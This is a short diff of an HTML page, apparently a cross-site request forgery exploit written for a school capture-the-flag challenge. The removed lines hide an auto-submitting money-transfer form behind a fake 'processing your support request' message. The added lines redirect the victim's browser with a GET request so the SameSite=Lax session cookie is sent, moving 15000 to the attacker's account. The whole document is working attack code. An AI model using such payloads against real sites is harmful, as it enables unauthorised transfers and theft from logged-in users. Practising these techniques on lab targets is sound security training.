@@ -1,23 +1,10 @@
 <!DOCTYPE html>
-<html lang="es">
-<head>
-    <meta charset="UTF-8">
-    <title>Cargando reporte...</title>
-</head>
+<html>
 <body>
-    <p>Estamos procesando su solicitud de soporte, por favor no cierre esta ventana...</p>
-    
-    <!-- Formulario oculto que apunta a la banca online -->
-    <form id="exploitForm" action="https://r17.retos.iesvirgendelcarmen.com/transfer" method="POST">
-        <!-- Tu nombre de usuario para recibir el dinero -->
-        <input type="hidden" name="to" value="VictorPrueba" />
-        <!-- Cantidad necesaria para ser cliente destacado -->
-        <input type="hidden" name="amount" value="15000" />
-    </form>
-
     <script>
-        // Envía el formulario automáticamente al cargar la página
-        document.getElementById('exploitForm').submit();
+        // Esto cambia la URL del navegador del bot. 
+        // Al ser una navegación (GET), la cookie SameSite=Lax se enviará.
+        window.location.href = "https://r17.retos.iesvirgendelcarmen.com/transfer?to=VictorPrueba&amount=15000";
     </script>
 </body>
 </html>
